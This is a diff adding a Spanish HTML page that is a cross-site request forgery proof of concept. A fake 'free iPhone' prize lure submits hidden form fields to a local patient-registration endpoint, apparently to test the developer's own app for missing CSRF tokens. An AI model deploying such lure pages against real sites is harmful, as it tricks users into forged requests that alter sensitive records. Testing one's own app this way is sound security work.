@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>¡Ganaste un iPhone gratis!</title>
+</head>
+<body style="font-family: Arial, sans-serif; text-align: center; padding: 50px;">
+
+    <h1>🎁 ¡Felicidades! Has sido seleccionado</h1>
+    <p>Haz clic en el botón de abajo para reclamar tu premio antes de que expire el tiempo.</p>
+    
+    <!-- URL CORREGIDA: Apunta directo a tu ruta real -->
+    <form action="http://127.0.0.1:8080/paciente/nuevo" method="POST">
+        <!-- Enviamos todos los campos que espera tu backend -->
+        <input type="hidden" name="nombre" value="HACKER CSRF FANTASMA">
+        <input type="hidden" name="documento" value="99988877-X">
+        <input type="hidden" name="fecha_nacimiento" value="1990-01-01">
+        <input type="hidden" name="historial" value="Inyección CSRF exitosa por falta de tokens de seguridad.">
+        
+        <button type="submit" style="background-color: red; color: white; padding: 15px 30px; font-size: 18px; border: none; cursor: pointer;">
+            RECLAMAR MI IPHONE AQUÍ
+        </button>
+    </form>
+
+</body>
+</html>
